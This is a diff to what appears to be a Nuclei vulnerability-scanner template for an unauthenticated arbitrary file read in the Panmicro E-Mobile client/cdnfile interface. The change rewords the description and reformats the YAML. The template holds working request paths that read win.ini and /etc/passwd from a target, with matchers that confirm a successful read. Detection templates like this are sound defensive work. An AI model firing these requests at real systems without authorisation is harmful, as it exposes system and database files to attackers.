@@ -4,11 +4,11 @@ info:
   name: Panmicro E-Mobile System - Arbitrary File Read
   author: s4e-io
   severity: high
-  description: |
-    The Panmicro E-Mobile client/cdnfile interface has an arbitrary file reading vulnerability. Unauthenticated attackers can use this vulnerability to read important system files, database configuration files, and so on.
+  description: |-
+    A flaw in the Panmicro E-Mobile system allows unauthorized access to sensitive files. This could expose critical system or database configurations. The IT team should investigate and apply vendor security updates.
   reference:
-    - http://cn-sec.com/archives/3182931.html
-    - https://cn-sec.com/archives/3188605.html
+  - http://cn-sec.com/archives/3182931.html
+  - https://cn-sec.com/archives/3188605.html
   metadata:
     verified: true
     max-request: 2
@@ -18,18 +18,18 @@ info:
   tags: panmicro,e-mobile,lfi,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/client/cdnfile/1C/Windows/win.ini?windows"
-      - "{{BaseURL}}/client/cdnfile/C/etc/passwd?linux"
+- method: GET
+  path:
+  - "{{BaseURL}}/client/cdnfile/1C/Windows/win.ini?windows"
+  - "{{BaseURL}}/client/cdnfile/C/etc/passwd?linux"
 
-    stop-at-first-match: true
-    matchers:
-      - type: dsl
-        dsl:
-          - 'contains_all(body,"bit app support","fonts","extensions") || regex("root:.*:0:0:", body)'
-          - 'contains_any(header,"application/octet-stream", "text/plain")'
-          - 'contains(header," attachment; filename=")'
-          - 'status_code == 200'
-        condition: and
+  stop-at-first-match: true
+  matchers:
+  - type: dsl
+    dsl:
+    - 'contains_all(body,"bit app support","fonts","extensions") || regex("root:.*:0:0:", body)'
+    - 'contains_any(header,"application/octet-stream", "text/plain")'
+    - 'contains(header," attachment; filename=")'
+    - 'status_code == 200'
+    condition: and
 # digest: 4a0a0047304502205f341075adc19dc549dcae50179197ddda37232e1fbbad2116fd0b9476a7f25f022100cc87b03630e3320b8141c32c02453efd0a23ebdf28c1c1ef6c32bf218dc52c20:922c64590222798bb761d5b6d8e72950
